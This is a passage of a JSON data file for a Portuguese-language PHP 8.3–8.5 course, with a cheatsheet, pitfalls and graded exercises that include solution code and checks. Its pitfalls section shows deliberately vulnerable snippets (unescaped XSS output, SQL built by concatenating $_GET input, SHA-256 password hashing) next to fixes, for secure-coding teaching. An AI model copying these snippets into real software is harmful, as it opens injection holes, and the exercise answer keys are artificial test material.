@@ -1,0 +1,929 @@
+{
+  "slug": "php",
+  "name": "PHP",
+  "tagline": "PHP 8.3–8.5 moderno para web, APIs e CLI com tipagem estrita, OOP expressiva, Composer PSR-4 e PDO seguro.",
+  "versionFocus": "PHP 8.3–8.5",
+  "executionMode": "local-lab",
+  "recommendedOrder": 4,
+  "overview": {
+    "summary": "PHP moderno (séries 8.3–8.5) evoluiu de scripts simples de template para uma linguagem robusta, tipada e performática para aplicações web, APIs REST e ferramentas CLI. Impulsionado pelo Zend Engine com OPcache e pelo gerenciador Composer, combina produtividade imediata com arquitetura orientada a objetos limpa e segura.",
+    "howItWorks": "O coração da execução é a **Zend Engine**, que realiza análise léxica/sintática, gera **Opcodes** e os executa em uma máquina virtual otimizada. Em produção, a extensão **OPcache** mantém esses Opcodes pré-compilados em memória compartilhada entre requisições (eliminando re-parsing de disco a cada acesso), enquanto o **JIT** (*Just-In-Time*) opcional compila trechos quentes para código nativo x86/ARM.\n\nO PHP conecta-se ao ambiente por meio de **SAPIs** (*Server APIs*): **`cli`** para scripts e workers no terminal, o **servidor web embutido (`php -S 127.0.0.1:8000`)** para desenvolvimento local rápido, e o **PHP-FPM** (*FastCGI Process Manager*) atrás de Nginx ou Apache em produção.\n\nSua característica arquitetural marcante é o ciclo **shared-nothing por requisição**: cada requisição HTTP nasce com estado limpo, aloca memória própria e libera tudo ao terminar a resposta. Isso isola falhas e evita vazamentos de memória acumulados entre usuários — um contraste direto com processos de longa duração como Node.js.\n\nNo **PHP 8.x moderno**, o código idiomático adota **`declare(strict_types=1);`**, *union/intersection types*, **`match`** (expressão estrita e exaustiva), **Backed Enums**, classes/propriedades **`readonly`**, **Constructor Property Promotion** e **Attributes (`#[...]`)** nativos. A organização de projetos segue o gerenciador **Composer** com autoloading **PSR-4** e estilo de código **PSR-12 / PER**.",
+    "useCases": [
+      "Aplicações web server-side, portais, e-commerce e SaaS com Laravel ou Symfony",
+      "APIs REST/JSON e BFFs com tipagem estrita, validação clara e persistência via PDO",
+      "Scripts CLI de automação, migrações de banco e filas em background (workers)",
+      "Sistemas de conteúdo e plataformas extensíveis com ecossistema maduro de pacotes Composer"
+    ],
+    "whenNotToUse": [
+      "Interfaces interativas no navegador (use JavaScript ou TypeScript no frontend)",
+      "Jogos multiplayer ou brokers WebSocket de latência sub-milissegundo sem runtimes assíncronos dedicados (como Swoole/ReactPHP)",
+      "Treinamento de redes neurais ou computação numérica pesada em GPU",
+      "Drivers de kernel ou sistemas embarcados com restrição extrema de memória"
+    ],
+    "prerequisites": [
+      "Lógica de programação (condicionais, laços, funções e arrays associativos/listas)",
+      "Fundamentos de Web (HTTP GET/POST, formulários HTML, headers e JSON)",
+      "Noções básicas de SQL (SELECT, INSERT, UPDATE, chaves primárias e transações)"
+    ],
+    "ecosystem": {
+      "packageManager": "Composer",
+      "officialDocsUrl": "https://www.php.net/manual/pt_BR/",
+      "keyTools": [
+        {
+          "name": "Composer",
+          "category": "Gerenciador de Pacotes",
+          "description": "Gerencia dependências (packagist.org) e gera autoloading automático padrão PSR-4."
+        },
+        {
+          "name": "Laravel / Symfony",
+          "category": "Frameworks Full-Stack & API",
+          "description": "Frameworks líderes para construir APIs, filas, autenticação, ORM e aplicações empresariais."
+        },
+        {
+          "name": "PHPUnit & Pest",
+          "category": "Testes Automatizados",
+          "description": "Frameworks padrão da indústria para testes unitários, de integração e de arquitetura."
+        },
+        {
+          "name": "PHPStan / Psalm",
+          "category": "Análise Estática",
+          "description": "Verificadores estáticos de tipos (níveis 0–9) que detectam bugs antes mesmo da execução."
+        },
+        {
+          "name": "PDO (PHP Data Objects)",
+          "category": "Banco de Dados",
+          "description": "Camada nativa unificada para SQLite, PostgreSQL e MySQL com suporte a Prepared Statements."
+        },
+        {
+          "name": "Xdebug",
+          "category": "Debugging & Profiling",
+          "description": "Extensão para breakpoints passo a passo na IDE, stack traces ricos e cobertura de testes."
+        }
+      ]
+    }
+  },
+  "roadmap": [
+    {
+      "level": "iniciante",
+      "title": "PHP 8+ Moderno, CLI e Servidor Embutido",
+      "milestones": [
+        "Instalar PHP 8.3–8.5 com extensão pdo_sqlite habilitada e testar php -v e php -S",
+        "Ativar declare(strict_types=1) e tipar parâmetros, retornos e union types",
+        "Substituir switch legado por expressões match estritas e usar nullsafe (?->)",
+        "Manipular listas e dicionários com array_map, array_filter e json_encode(..., JSON_THROW_ON_ERROR)"
+      ]
+    },
+    {
+      "level": "intermediario",
+      "title": "OOP Expressiva, PSR-4 e Web Segura",
+      "milestones": [
+        "Modelar domínios imutáveis com Constructor Property Promotion, readonly e Backed Enums",
+        "Desacoplar serviços usando interfaces, namespaces e autoload PSR-4 via Composer",
+        "Prevenir XSS com htmlspecialchars(..., ENT_QUOTES, \"UTF-8\") e proteger senhas com password_hash",
+        "Construir endpoints JSON com cabeçalhos corretos e parseamento seguro de php://input"
+      ]
+    },
+    {
+      "level": "avancado",
+      "title": "Persistência PDO, Transações e Testes",
+      "milestones": [
+        "Conectar em SQLite via PDO com ATTR_ERRMODE => ERRMODE_EXCEPTION",
+        "Blindar todas as queries com Prepared Statements contra SQL Injection",
+        "Garantir atomicidade financeira/negocial com beginTransaction, commit e rollBack",
+        "Criar exceções de domínio semânticas e suítes de testes automatizados (PHPUnit/assertions)"
+      ]
+    }
+  ],
+  "localSetupGuide": {
+    "windows": [
+      "Opção rápida via winget no PowerShell: winget install PHP.PHP.8.4 (ou instale Laragon / ZIP oficial de windows.php.net em C:\\php).",
+      "Adicione a pasta do php.exe ao PATH do usuário no PowerShell caso ainda não esteja: [Environment]::SetEnvironmentVariable(\"Path\", $env:Path + \";C:\\php\", \"User\") e reabra o terminal.",
+      "Copie php.ini-development para php.ini na pasta do PHP e descomente (remova o ;) as linhas: extension=pdo_sqlite, extension=sqlite3, extension=mbstring e extension=openssl.",
+      "Instale o Composer pelo instalador oficial Windows (getcomposer.org) e confirme ambos com php -v; composer --version."
+    ],
+    "linuxMac": [
+      "Ubuntu/Debian: sudo apt update && sudo apt install -y php-cli php-sqlite3 php-mbstring php-xml composer",
+      "macOS (Homebrew): brew install php composer",
+      "Verifique as extensões carregadas com php -m | grep -E \"PDO|pdo_sqlite|json\".",
+      "Para testar servidor web local em qualquer pasta: php -S 127.0.0.1:8000"
+    ],
+    "verifyCommand": "php -v",
+    "ideRecommendations": [
+      "Visual Studio Code com PHP Intelephense e PHP Debug",
+      "PhpStorm (análise estática nativa, refactoring PSR-4 e integração PHPUnit/Composer)",
+      "Laravel Herd / Laragon como suítes locais prontas para Windows/macOS"
+    ],
+    "commonSetupErrors": [
+      {
+        "problem": "Erro \"php não é reconhecido como um comando interno ou externo\" no Windows",
+        "fix": "Inclua o diretório onde está o php.exe (ex.: C:\\php ou pasta do Laragon) no PATH do Windows e abra um novo PowerShell."
+      },
+      {
+        "problem": "PDOException: could not find driver ao usar sqlite",
+        "fix": "Localize o arquivo ativo com `php --ini`, abra o `php.ini` e descomente `extension=pdo_sqlite` (e `extension_dir = \"ext\"` no Windows)."
+      },
+      {
+        "problem": "Warning: Cannot modify header information - headers already sent",
+        "fix": "Evite espaços em branco ou echo antes de `<?php`, `header()`, `http_response_code()` ou `session_start()`. Em arquivos só PHP, omita a tag de fechamento `?>`."
+      },
+      {
+        "problem": "Coerção silenciosa transformando string \"10abc\" em int(10)",
+        "fix": "Adicione `declare(strict_types=1);` logo na primeira linha após `<?php` em todos os arquivos."
+      },
+      {
+        "problem": "php -S retorna 404 para rotas dinâmicas como /api/notas",
+        "fix": "Ao usar o servidor embutido com roteador único, informe o script roteador: `php -S 127.0.0.1:8000 index.php`."
+      }
+    ]
+  },
+  "cheatsheet": [
+    {
+      "category": "CLI, Servidor & Tipagem Estrita",
+      "items": [
+        {
+          "label": "Ativar tipagem estrita",
+          "snippet": "<?php\ndeclare(strict_types=1);",
+          "note": "Deve ser a primeira instrução do arquivo para impedir coerções implícitas em chamadas de função."
+        },
+        {
+          "label": "Subir servidor web local",
+          "snippet": "php -S 127.0.0.1:8000 router.php",
+          "note": "Ideal para laboratório local e testes de APIs REST sem instalar Apache/Nginx."
+        },
+        {
+          "label": "Expressão match (PHP 8+)",
+          "snippet": "$label = match ($status) {\n  200, 201 => 'Sucesso',\n  404 => 'Não encontrado',\n  default => 'Erro',\n};",
+          "note": "Compara com === (estrito), retorna valor e lança UnhandledMatchError se faltar caso."
+        },
+        {
+          "label": "Nullsafe (?->) e Null Coalescing (??)",
+          "snippet": "$city = $user?->address?->city ?? 'N/A';",
+          "note": "Evita warnings/erros ao acessar propriedades em objetos potencialmente null."
+        }
+      ]
+    },
+    {
+      "category": "Arrays, Strings & JSON",
+      "items": [
+        {
+          "label": "Filtrar e mapear com Arrow Functions",
+          "snippet": "$ativos = array_values(array_filter($itens, fn($i) => $i['ativo']));",
+          "note": "Arrow functions fn($x) => ... capturam variáveis externas por valor automaticamente."
+        },
+        {
+          "label": "Verificações nativas de string (PHP 8+)",
+          "snippet": "str_starts_with($path, '/api/');\nstr_contains($email, '@');",
+          "note": "Substitui strpos(...) !== false com muito mais legibilidade."
+        },
+        {
+          "label": "Desestruturação de arrays",
+          "snippet": "[$status, $body] = [$res['status'], $res['body']];",
+          "note": "Funciona também em foreach ($pairs as [$k, $v])."
+        },
+        {
+          "label": "JSON seguro com exceção explícita",
+          "snippet": "$data = json_decode($raw, true, 512, JSON_THROW_ON_ERROR);\n$json = json_encode($data, JSON_THROW_ON_ERROR | JSON_UNESCAPED_UNICODE);",
+          "note": "Evita falhas silenciosas que retornam null sem avisar."
+        }
+      ]
+    },
+    {
+      "category": "OOP Moderna & PSR-4",
+      "items": [
+        {
+          "label": "Constructor Promotion + readonly",
+          "snippet": "final readonly class Course {\n  public function __construct(\n    public string $slug,\n    public string $title,\n  ) {}\n}",
+          "note": "Declara, tipa e atribui propriedades imutáveis diretamente no construtor."
+        },
+        {
+          "label": "Backed Enum tipado (PHP 8.1+)",
+          "snippet": "enum Level: string {\n  case Beginner = 'iniciante';\n  case Advanced = 'avancado';\n}",
+          "note": "Acesse o valor com $level->value ou converta de string com Level::tryFrom($raw)."
+        },
+        {
+          "label": "Contrato com Interface",
+          "snippet": "interface NotifierInterface {\n  public function send(string $msg): void;\n}",
+          "note": "Permite injeção de dependência e mocks fáceis em testes."
+        },
+        {
+          "label": "Autoload PSR-4 no composer.json",
+          "snippet": "\"autoload\": { \"psr-4\": { \"App\\\\\": \"src/\" } }",
+          "note": "Mapeia o namespace App\\Modulo\\Classe para src/Modulo/Classe.php (rode composer dump-autoload)."
+        }
+      ]
+    },
+    {
+      "category": "Web Segura & PDO SQLite",
+      "items": [
+        {
+          "label": "Escapar saída HTML contra XSS",
+          "snippet": "htmlspecialchars($input, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8');",
+          "note": "Converte <, >, & e aspas antes de renderizar qualquer dado de usuário em HTML."
+        },
+        {
+          "label": "Hash e verificação de senhas",
+          "snippet": "$hash = password_hash($plain, PASSWORD_DEFAULT);\n$ok = password_verify($plain, $hash);",
+          "note": "Usa bcrypt/argon2 com salt aleatório embutido e comparação segura contra timing attacks."
+        },
+        {
+          "label": "Conexão PDO SQLite segura",
+          "snippet": "$pdo = new PDO('sqlite:app.db', null, null, [\n  PDO::ATTR_ERRMODE => PDO::ERRMODE_EXCEPTION,\n  PDO::ATTR_DEFAULT_FETCH_MODE => PDO::FETCH_ASSOC,\n]);",
+          "note": "Força exceções em erros SQL e retorna arrays associativos limpos."
+        },
+        {
+          "label": "Prepared Statement com PDO",
+          "snippet": "$stmt = $pdo->prepare('SELECT * FROM users WHERE email = :email');\n$stmt->execute([':email' => $email]);",
+          "note": "Separa código SQL dos dados, neutralizando SQL Injection."
+        }
+      ]
+    }
+  ],
+  "commonPitfalls": [
+    {
+      "title": "Comparação frouxa (==) em vez de estrita (===)",
+      "badExample": "if ($_GET['page'] == 0) { /* \"abc\" == 0 era true no PHP 7! */ }",
+      "goodExample": "if (($_GET['page'] ?? '') === '0') { /* compara tipo e valor */ }",
+      "explanation": "A comparação == realiza coerções entre strings, números e booleanos. Sempre use === e !== em PHP moderno."
+    },
+    {
+      "title": "Omitir declare(strict_types=1) em arquivos de negócio",
+      "badExample": "<?php\nfunction sum(int $a, int $b): int { return $a + $b; }\necho sum(\"2\", \"3\"); // funciona silenciosamente!",
+      "goodExample": "<?php\ndeclare(strict_types=1);\nfunction sum(int $a, int $b): int { return $a + $b; }",
+      "explanation": "Sem strict_types=1, strings numéricas e floats truncados são convertidos silenciosamente, mascarando bugs de contrato."
+    },
+    {
+      "title": "Cross-Site Scripting (XSS) ao imprimir dados sem escape",
+      "badExample": "echo \"<p>Olá, \" . $_GET['nome'] . \"</p>\";",
+      "goodExample": "$safe = htmlspecialchars($_GET['nome'] ?? '', ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8');\necho \"<p>Olá, {$safe}</p>\";",
+      "explanation": "Imprimir entrada de usuário direto no HTML permite execução de <script> malicioso no navegador da vítima."
+    },
+    {
+      "title": "SQL Injection por concatenação de variáveis no PDO",
+      "badExample": "$pdo->query(\"SELECT * FROM users WHERE id = \" . $_GET['id']);",
+      "goodExample": "$stmt = $pdo->prepare('SELECT * FROM users WHERE id = ?');\n$stmt->execute([(int) $id]);",
+      "explanation": "Nunca interpole entrada externa na query SQL. Prepared statements parametrizam os dados de forma segura no driver."
+    },
+    {
+      "title": "Usar MD5/SHA256 para armazenar senhas",
+      "badExample": "$hash = hash('sha256', $password);",
+      "goodExample": "$hash = password_hash($password, PASSWORD_DEFAULT);",
+      "explanation": "Hashes rápidos como MD5 e SHA256 podem ser quebrados em bilhões de tentativas por segundo em GPU. password_hash usa algoritmos lentos com salt único."
+    },
+    {
+      "title": "Ignorar erros de json_decode sem JSON_THROW_ON_ERROR",
+      "badExample": "$payload = json_decode($rawBody, true); // retorna null se inválido!",
+      "goodExample": "$payload = json_decode($rawBody, true, 512, JSON_THROW_ON_ERROR);",
+      "explanation": "Sem a flag JSON_THROW_ON_ERROR, um JSON quebrado retorna null silenciosamente e gera erros confusos adiante."
+    }
+  ],
+  "glossary": [
+    {
+      "term": "Zend Engine",
+      "definition": "Motor interno do PHP que compila código fonte em Opcodes e os executa."
+    },
+    {
+      "term": "OPcache",
+      "definition": "Extensão nativa que mantém Opcodes compilados em memória compartilhada entre requisições HTTP."
+    },
+    {
+      "term": "SAPI",
+      "definition": "Server API — camada de integração do PHP com o ambiente (cli, php-fpm, servidor embutido, Apache)."
+    },
+    {
+      "term": "PHP-FPM",
+      "definition": "FastCGI Process Manager: gerenciador de pool de workers PHP usado atrás de Nginx/Apache em produção."
+    },
+    {
+      "term": "Shared-Nothing",
+      "definition": "Modelo de execução em que cada requisição HTTP inicia com memória limpa e descarta tudo ao finalizar."
+    },
+    {
+      "term": "strict_types",
+      "definition": "Diretiva declare(strict_types=1) que exige correspondência exata de tipos em chamadas de função/método."
+    },
+    {
+      "term": "Constructor Promotion",
+      "definition": "Sintaxe do PHP 8+ que declara e inicializa propriedades diretamente nos parâmetros do __construct."
+    },
+    {
+      "term": "Backed Enum",
+      "definition": "Enumeração PHP associada a um tipo escalar único (string ou int) com suporte nativo a ::from() e ::tryFrom()."
+    },
+    {
+      "term": "PSR-4",
+      "definition": "Especificação PHP-FIG que padroniza o mapeamento automático entre namespaces e caminhos de arquivos."
+    },
+    {
+      "term": "Composer",
+      "definition": "Gerenciador oficial de dependências e autoloading para projetos PHP modernos."
+    },
+    {
+      "term": "PDO",
+      "definition": "PHP Data Objects: extensão nativa e padronizada para acesso a bancos relacionais com prepared statements."
+    },
+    {
+      "term": "Prepared Statement",
+      "definition": "Instrução SQL pré-compilada com placeholders (? ou :nome) que impede SQL Injection."
+    }
+  ],
+  "modules": [
+    {
+      "id": "php-m1",
+      "title": "PHP 8+ Moderno: CLI, Tipagem Estrita, match & Arrays",
+      "level": "iniciante",
+      "description": "Domine a base do PHP 8.3–8.5: execução CLI, strict_types, expressões match, operador nullsafe e manipulação funcional de arrays/JSON.",
+      "lessons": [
+        {
+          "id": "php-m1-01-cli-strict-types",
+          "title": "PHP CLI, declare(strict_types=1) e Tipos Escalares/Union",
+          "level": "iniciante",
+          "estimatedMinutes": 25,
+          "objectives": [
+            "Executar scripts PHP via linha de comando (SAPI CLI) sem precisar de servidor web",
+            "Habilitar declare(strict_types=1) e entender a diferença para coerção padrão",
+            "Declarar parâmetros e retornos com union types (int|float) e capturar TypeError"
+          ],
+          "contentMarkdown": "## Adeus ao PHP frouxo: `declare(strict_types=1);`\n\nPor padrão histórico, o PHP tenta converter tipos automaticamente ao chamar uma função (ex.: passar `\"10\"` para um parâmetro `int`). Embora pareça conveniente, isso oculta bugs graves de entrada de dados.\n\nAo incluir **`declare(strict_types=1);`** no topo do arquivo, o PHP passa a rejeitar tipos incompatíveis lançando **`TypeError`** imediatamente:\n\n```php\n<?php\ndeclare(strict_types=1);\n\nfunction calculateDiscount(float $price, int|float $percent): float {\n    if ($percent < 0 || $percent > 100) {\n        throw new InvalidArgumentException('Percentual inválido');\n    }\n    return round($price * (1 - $percent / 100), 2);\n}\n```\n\n> **Nota sobre `int` -> `float`:** Mesmo com `strict_types=1`, passar um `int` onde se espera `float` é permitido (widening seguro), mas passar `string` gera `TypeError`.\n\n### Omitir `?>` em arquivos PHP puros\n\nConforme a recomendação **PSR-12**, arquivos que contêm apenas código PHP **não devem fechar a tag `?>`** no final, evitando envio acidental de linhas em branco para a saída HTTP.",
+          "keyTakeaways": [
+            "declare(strict_types=1); deve aparecer no topo de todo arquivo PHP moderno.",
+            "Union types como int|float expressam contratos claros sem recorrer a mixed.",
+            "Arquivos puramente PHP omitem a tag de fechamento ?> (PSR-12)."
+          ],
+          "practice": {
+            "mode": "local-php",
+            "title": "Calculadora de Descontos com Strict Types",
+            "instructions": "Complete `aula-01-tipos.php` com `declare(strict_types=1);`, implemente `calculateDiscount(float $price, int|float $percent): float` validando faixa `0..100`, teste uma chamada válida e capture o `TypeError` ao passar intencionalmente uma string para comprovar a tipagem estrita.",
+            "files": {
+              "filename": "aula-01-tipos.php",
+              "code": "<?php\n// TODO: habilitar tipagem estrita aqui\n\nfunction calculateDiscount($price, $percent)\n{\n    // TODO: tipar parâmetros (float $price, int|float $percent): float e calcular desconto\n    return 0.0;\n}\n\necho \"Final: \" . number_format(calculateDiscount(200.0, 15), 2, \".\", \"\") . PHP_EOL;\n// TODO: testar chamada com string e capturar TypeError\n"
+            },
+            "solutionCode": "<?php\ndeclare(strict_types=1);\n\nfunction calculateDiscount(float $price, int|float $percent): float\n{\n    if ($percent < 0 || $percent > 100) {\n        throw new InvalidArgumentException('Percentual fora da faixa 0..100');\n    }\n    return round($price * (1 - $percent / 100), 2);\n}\n\necho \"Final: \" . number_format(calculateDiscount(200.0, 15), 2, \".\", \"\") . PHP_EOL;\n\ntry {\n    // @phpstan-ignore-next-line\n    calculateDiscount(\"200\", 10);\n} catch (TypeError $e) {\n    echo \"Bloqueado strict_types: TypeError capturado\" . PHP_EOL;\n}\n",
+            "expectedConsoleOutput": [
+              "Final: 170.00",
+              "Bloqueado strict_types: TypeError capturado"
+            ],
+            "checks": [
+              {
+                "id": "chk-strict-types",
+                "description": "Declara strict_types=1 no início do arquivo",
+                "type": "code-includes",
+                "target": "declare(strict_types=1);"
+              },
+              {
+                "id": "chk-union-type",
+                "description": "Usa union type int|float no parâmetro $percent",
+                "type": "code-includes",
+                "target": "int|float $percent"
+              },
+              {
+                "id": "chk-return-type",
+                "description": "Declara tipo de retorno : float",
+                "type": "code-includes",
+                "target": "): float"
+              },
+              {
+                "id": "chk-catch-typeerror",
+                "description": "Captura TypeError em bloco try/catch",
+                "type": "code-regex",
+                "target": "catch\\s*\\(\\s*TypeError\\s+\\$\\w+\\s*\\)"
+              }
+            ],
+            "localLab": {
+              "prerequisites": [
+                "PHP 8.3 ou superior no PATH (`php -v`)"
+              ],
+              "quickCreatePowerShell": "@'\n<?php\ndeclare(strict_types=1);\nfunction calculateDiscount(float $price, int|float $percent): float {\n    if ($percent < 0 || $percent > 100) throw new InvalidArgumentException('Percentual inválido');\n    return round($price * (1 - $percent / 100), 2);\n}\necho \"Final: \" . number_format(calculateDiscount(200.0, 15), 2, \".\", \"\") . PHP_EOL;\ntry { calculateDiscount(\"200\", 10); } catch (TypeError $e) { echo \"Bloqueado strict_types: TypeError capturado\" . PHP_EOL; }\n'@ | Set-Content -Path aula-01-tipos.php -Encoding UTF8; php aula-01-tipos.php",
+              "quickCreateBash": "cat << 'EOF' > aula-01-tipos.php\n<?php\ndeclare(strict_types=1);\nfunction calculateDiscount(float $price, int|float $percent): float {\n    if ($percent < 0 || $percent > 100) throw new InvalidArgumentException('Percentual inválido');\n    return round($price * (1 - $percent / 100), 2);\n}\necho \"Final: \" . number_format(calculateDiscount(200.0, 15), 2, \".\", \"\") . PHP_EOL;\ntry { calculateDiscount(\"200\", 10); } catch (TypeError $e) { echo \"Bloqueado strict_types: TypeError capturado\" . PHP_EOL; }\nEOF\nphp aula-01-tipos.php",
+              "runCommand": "php aula-01-tipos.php",
+              "howToVerifyLocally": [
+                "Execute `php aula-01-tipos.php` e verifique `Final: 170.00` seguido de `Bloqueado strict_types: TypeError capturado`."
+              ],
+              "troubleshooting": [
+                "Se o TypeError não acontecer, confirme se `declare(strict_types=1);` está na primeira instrução logo após `<?php`."
+              ]
+            }
+          }
+        },
+        {
+          "id": "php-m1-02-match-arrays",
+          "title": "Expressões match, Nullsafe (?->) e Pipelines de Arrays",
+          "level": "iniciante",
+          "estimatedMinutes": 25,
+          "objectives": [
+            "Substituir blocos switch verbosos por expressões match estritas (===)",
+            "Filtrar e transformar coleções com array_filter, array_map e arrow functions fn()",
+            "Serializar estruturas em JSON com JSON_THROW_ON_ERROR"
+          ],
+          "contentMarkdown": "## `match` vs `switch` no PHP 8+\n\nO antigo `switch` compara com `==` (frouxo), exige `break` manual em cada ramo e não retorna valor diretamente. A expressão **`match`** resolve os três problemas:\n\n- Usa comparação estrita (`===`).\n- Retorna um valor diretamente para atribuição.\n- Não precisa de `break` e lança `UnhandledMatchError` se nenhum braço casar.\n\n```php\n$badge = match ($level) {\n    'iniciante' => 'Base',\n    'intermediario' => 'Prática',\n    'avancado' => 'Arquitetura',\n    default => 'Outro',\n};\n```\n\n### Arrays Associativos e Listas (`array_values`)\n\nAtenção a uma peculiaridade importante do PHP: **`array_filter` preserva as chaves originais**! Se você filtrar uma lista `[0, 1, 2]` removendo o índice `1`, o array resultante terá chaves `[0, 2]`, e o `json_encode` o serializará como **objeto JSON** `{\"0\": ..., \"2\": ...}` em vez de array `[\"...\", \"...\"]`. Sempre envolva com **`array_values(...)`** quando quiser garantir um array JSON indexado.",
+          "keyTakeaways": [
+            "match usa ===, evita fall-through acidental e retorna valor diretamente.",
+            "Sempre aplique array_values() após array_filter() antes de chamar json_encode em listas.",
+            "Arrow functions fn($x) => ... tornam array_map e array_filter concisos e legíveis."
+          ],
+          "practice": {
+            "mode": "local-php",
+            "title": "Classificador de Aulas com match e JSON Seguro",
+            "instructions": "Complete `aula-02-match-arrays.php` usando `match` para mapear níveis (`iniciante`, `intermediario`, `avancado`) para rótulos, `array_filter` + `array_values` para selecionar apenas aulas publicadas, `array_map` para formatar os itens e `json_encode(..., JSON_THROW_ON_ERROR | JSON_UNESCAPED_UNICODE)`.",
+            "files": {
+              "filename": "aula-02-match-arrays.php",
+              "code": "<?php\ndeclare(strict_types=1);\n\n$lessons = [\n    ['title' => 'CLI e Tipos', 'level' => 'iniciante', 'published' => true],\n    ['title' => 'Rascunho Interno', 'level' => 'avancado', 'published' => false],\n    ['title' => 'PDO SQLite', 'level' => 'avancado', 'published' => true],\n];\n\nfunction mapLevelBadge(string $level): string\n{\n    // TODO: usar match ($level) com iniciante, intermediario, avancado e default\n    return $level;\n}\n\n// TODO: filtrar published === true (com array_values) e mapear título + badge\necho json_encode([], JSON_THROW_ON_ERROR) . PHP_EOL;\n"
+            },
+            "solutionCode": "<?php\ndeclare(strict_types=1);\n\n$lessons = [\n    ['title' => 'CLI e Tipos', 'level' => 'iniciante', 'published' => true],\n    ['title' => 'Rascunho Interno', 'level' => 'avancado', 'published' => false],\n    ['title' => 'PDO SQLite', 'level' => 'avancado', 'published' => true],\n];\n\nfunction mapLevelBadge(string $level): string\n{\n    return match ($level) {\n        'iniciante' => 'Base',\n        'intermediario' => 'Prática',\n        'avancado' => 'Arquitetura',\n        default => 'Geral',\n    };\n}\n\n$published = array_values(array_filter($lessons, fn(array $l): bool => $l['published'] === true));\n$formatted = array_map(fn(array $l): array => [\n    'title' => $l['title'],\n    'badge' => mapLevelBadge($l['level']),\n], $published);\n\necho json_encode($formatted, JSON_THROW_ON_ERROR | JSON_UNESCAPED_UNICODE) . PHP_EOL;\n",
+            "expectedConsoleOutput": [
+              "[{\"title\":\"CLI e Tipos\",\"badge\":\"Base\"},{\"title\":\"PDO SQLite\",\"badge\":\"Arquitetura\"}]"
+            ],
+            "checks": [
+              {
+                "id": "chk-match-expr",
+                "description": "Utiliza expressão match ($level)",
+                "type": "code-regex",
+                "target": "match\\s*\\(\\s*\\$level\\s*\\)"
+              },
+              {
+                "id": "chk-array-values-filter",
+                "description": "Preserva lista JSON indexada com array_values(array_filter(...))",
+                "type": "code-includes",
+                "target": "array_values(array_filter("
+              },
+              {
+                "id": "chk-array-map",
+                "description": "Transforma itens com array_map e arrow function fn()",
+                "type": "code-regex",
+                "target": "array_map\\s*\\(\\s*fn\\s*\\("
+              },
+              {
+                "id": "chk-json-throw",
+                "description": "Usa JSON_THROW_ON_ERROR no json_encode",
+                "type": "code-includes",
+                "target": "JSON_THROW_ON_ERROR"
+              }
+            ],
+            "localLab": {
+              "prerequisites": [
+                "PHP 8.3+"
+              ],
+              "quickCreatePowerShell": "@'\n<?php\ndeclare(strict_types=1);\n$lessons = [\n    ['title' => 'CLI e Tipos', 'level' => 'iniciante', 'published' => true],\n    ['title' => 'Rascunho Interno', 'level' => 'avancado', 'published' => false],\n    ['title' => 'PDO SQLite', 'level' => 'avancado', 'published' => true],\n];\nfunction mapLevelBadge(string $level): string {\n    return match ($level) {\n        'iniciante' => 'Base',\n        'intermediario' => 'Prática',\n        'avancado' => 'Arquitetura',\n        default => 'Geral',\n    };\n}\n$published = array_values(array_filter($lessons, fn(array $l): bool => $l['published'] === true));\n$formatted = array_map(fn(array $l): array => ['title' => $l['title'], 'badge' => mapLevelBadge($l['level'])], $published);\necho json_encode($formatted, JSON_THROW_ON_ERROR | JSON_UNESCAPED_UNICODE) . PHP_EOL;\n'@ | Set-Content -Path aula-02-match-arrays.php -Encoding UTF8; php aula-02-match-arrays.php",
+              "quickCreateBash": "cat << 'EOF' > aula-02-match-arrays.php\n<?php\ndeclare(strict_types=1);\n$lessons = [\n    ['title' => 'CLI e Tipos', 'level' => 'iniciante', 'published' => true],\n    ['title' => 'Rascunho Interno', 'level' => 'avancado', 'published' => false],\n    ['title' => 'PDO SQLite', 'level' => 'avancado', 'published' => true],\n];\nfunction mapLevelBadge(string $level): string {\n    return match ($level) {\n        'iniciante' => 'Base',\n        'intermediario' => 'Prática',\n        'avancado' => 'Arquitetura',\n        default => 'Geral',\n    };\n}\n$published = array_values(array_filter($lessons, fn(array $l): bool => $l['published'] === true));\n$formatted = array_map(fn(array $l): array => ['title' => $l['title'], 'badge' => mapLevelBadge($l['level'])], $published);\necho json_encode($formatted, JSON_THROW_ON_ERROR | JSON_UNESCAPED_UNICODE) . PHP_EOL;\nEOF\nphp aula-02-match-arrays.php",
+              "runCommand": "php aula-02-match-arrays.php",
+              "howToVerifyLocally": [
+                "Confirme a saída JSON como array `[...]` contendo exatamente os 2 itens publicados."
+              ],
+              "troubleshooting": [
+                "Se a saída sair como `{\"0\":..., \"2\":...}`, faltou envolver o resultado de `array_filter` em `array_values(...)`."
+              ]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "id": "php-m2",
+      "title": "OOP Moderna, Enums, Interfaces & PSR-4",
+      "level": "intermediario",
+      "description": "Projete modelos imutáveis com Constructor Promotion, readonly, Backed Enums e desacoplamento via Interfaces seguindo padrões PSR-4.",
+      "lessons": [
+        {
+          "id": "php-m2-01-oop-readonly-enums",
+          "title": "Constructor Property Promotion, readonly e Backed Enums",
+          "level": "intermediario",
+          "estimatedMinutes": 30,
+          "objectives": [
+            "Eliminar boilerplate usando Constructor Property Promotion",
+            "Garantir imutabilidade estrutural com readonly class",
+            "Substituir constantes mágicas por Backed Enums tipados"
+          ],
+          "contentMarkdown": "## Objetos de Domínio Limpos no PHP 8.2–8.5\n\nAntes do PHP 8, criar um simples DTO exigia declarar a propriedade, repetir o parâmetro no `__construct` e escrever `$this->prop = $prop`. Com **Constructor Property Promotion** e **`readonly class`** (PHP 8.2+), a definição fica enxuta e imutável:\n\n```php\nenum CourseLevel: string\n{\n    case Beginner = 'iniciante';\n    case Intermediate = 'intermediario';\n    case Advanced = 'avancado';\n}\n\nfinal readonly class LessonSummary\n{\n    public function __construct(\n        public string $id,\n        public string $title,\n        public CourseLevel $level,\n        public int $minutes,\n    ) {}\n}\n```\n\nQualquer tentativa de alterar `$lesson->minutes = 99` fora do construtor dispara imediatamente um **`Error: Cannot modify readonly property`**, prevenindo mutações acidentais de estado.",
+          "keyTakeaways": [
+            "Backed Enums (enum X: string) restringem valores válidos no próprio sistema de tipos.",
+            "readonly class torna todas as propriedades da classe imutáveis após a construção.",
+            "CourseLevel::from($raw) valida strings externas lançando ValueError se inválidas."
+          ],
+          "practice": {
+            "mode": "local-php",
+            "title": "DTO Imutável de Aula com Backed Enum",
